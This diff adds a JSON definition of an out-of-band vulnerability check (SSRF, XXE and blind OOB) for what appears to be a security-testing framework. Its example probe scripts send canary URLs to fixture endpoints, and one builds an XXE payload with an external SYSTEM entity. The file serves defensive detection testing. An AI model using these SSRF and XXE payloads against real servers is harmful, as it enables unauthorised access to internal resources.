@@ -1,0 +1,191 @@
+{
+  "nonAuthz": true,
+  "effectPlane": "sink_boundary",
+  "summary": "The target calls back the host-minted out-of-band canary.",
+  "note": "Required:
+ a bare kovo.mint('oobCanary',
+ { carrier:
+ 'inert' }) in its OWN `control` exchange on the probe's route + slot.
+ Create -> trigger flows:
+ the SAME create -> id -> trigger (`afterRead`) per arm,
+ control first;
+ never resend a canary.
+ Blind:
+ carrier:
+ 'imds' | 'internal'.
+ blind_oob = any other server-side lookup (command,
+ template,
+ naming).
+ A bare webhook fetch is by design:
+ bind a readback or internal carrier,
+ or prove egress_exfil.",
+  "personas": "any",
+  "isolation": {
+    "kind": "token_unique"
+  },
+  "kind": "route",
+  "canonicalName": "oob_custody",
+  "sealedAs": "oob_custody",
+  "settlement": "terminal",
+  "kernelVulnClass": "oob",
+  "aliases": [
+    "oob",
+    "ssrf",
+    "blind_ssrf",
+    "xxe",
+    "blind_oob"
+  ],
+  "modes": [
+    {
+      "dialectId": "oob_custody",
+      "mode": "ssrf",
+      "personas": "any",
+      "requiredRoles": [
+        "probe"
+      ],
+      "optionalRoles": [
+        "afterRead"
+      ],
+      "roleAliases": {},
+      "hostRoles": [],
+      "requiredMints": [
+        "oobCanary"
+      ],
+      "requiredParams": [],
+      "chronologyGroups": [
+        [
+          "probe"
+        ]
+      ],
+      "requiresAnonControl": false,
+      "requiresHostWitness": false,
+      "probePrincipal": "attested_persona",
+      "syntax": {
+        "kind": "none"
+      },
+      "exampleScript": "// Lowest privilege first:
+ send the probe as 'anonymous',
+ then b,
+ then a;
+ an anonymous 401 at auth middleware\n
+// never rules out a session-reached sink;
+ the first to reproduce it is the finding's actor.\n
+const [a,
+ b] = kovo.personas\n
+const create = url => a.fetch('/fixture-b/webhooks',
+ { method:
+ 'POST',
+ json:
+ { url } })\n
+const deliver = async r => a.fetch('/fixture-b/webhooks/' + (await r.json()).id + '/deliver',
+ { method:
+ 'POST' })\n
+const control = await kovo.control(() => create(kovo.mint('oobCanary',
+ { carrier:
+ 'inert' })))\n
+await kovo.control('afterRead',
+ () => deliver(control))\n
+let made\n
+await kovo.probe(async () => (made = await create(kovo.mint('oobCanary'))),
+ { after:
+ () => deliver(made) })"
+    },
+    {
+      "dialectId": "oob_custody_xxe",
+      "mode": "xxe",
+      "personas": "any",
+      "requiredRoles": [
+        "probe"
+      ],
+      "optionalRoles": [
+        "afterRead"
+      ],
+      "roleAliases": {},
+      "hostRoles": [],
+      "requiredMints": [
+        "oobCanary"
+      ],
+      "requiredParams": [],
+      "chronologyGroups": [
+        [
+          "probe"
+        ]
+      ],
+      "requiresAnonControl": false,
+      "requiresHostWitness": false,
+      "probePrincipal": "attested_persona",
+      "syntax": {
+        "kind": "none"
+      },
+      "exampleScript": "// Lowest privilege first:
+ send the probe as 'anonymous',
+ then b,
+ then a;
+ an anonymous 401 at auth middleware\n
+// never rules out a session-reached sink;
+ the first to reproduce it is the finding's actor.\n
+const [a,
+ b] = kovo.personas\n
+const doc = url => '<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY e SYSTEM \"' + url + '\">]><r>&e;</r>'\n
+const post = url =>\n
+  a.fetch('/fixture-b/import',
+ { method:
+ 'POST',
+ headers:
+ { 'Content-Type':
+ 'application/xml' },
+ body:
+ doc(url) })\n
+await kovo.control(() => post(kovo.mint('oobCanary',
+ { carrier:
+ 'inert' })))\n
+await kovo.probe(() => post(kovo.mint('oobCanary')))"
+    },
+    {
+      "dialectId": "oob_custody_blind_oob",
+      "mode": "blind_oob",
+      "personas": "any",
+      "requiredRoles": [
+        "probe"
+      ],
+      "optionalRoles": [
+        "afterRead"
+      ],
+      "roleAliases": {},
+      "hostRoles": [],
+      "requiredMints": [
+        "oobCanary"
+      ],
+      "requiredParams": [],
+      "chronologyGroups": [
+        [
+          "probe"
+        ]
+      ],
+      "requiresAnonControl": false,
+      "requiresHostWitness": false,
+      "probePrincipal": "attested_persona",
+      "syntax": {
+        "kind": "none"
+      },
+      "exampleScript": "// Lowest privilege first:
+ send the probe as 'anonymous',
+ then b,
+ then a;
+ an anonymous 401 at auth middleware\n
+// never rules out a session-reached sink;
+ the first to reproduce it is the finding's actor.\n
+const [a,
+ b] = kovo.personas\n
+const post = target => a.fetch('/fixture-b/diagnostics',
+ { method:
+ 'POST',
+ json:
+ { target } })\n
+await kovo.control(() => post(kovo.mint('oobCanary',
+ { carrier:
+ 'inert' })))\n
+await kovo.probe(() => post(kovo.mint('oobCanary')))"
+    }
+  ]
+}
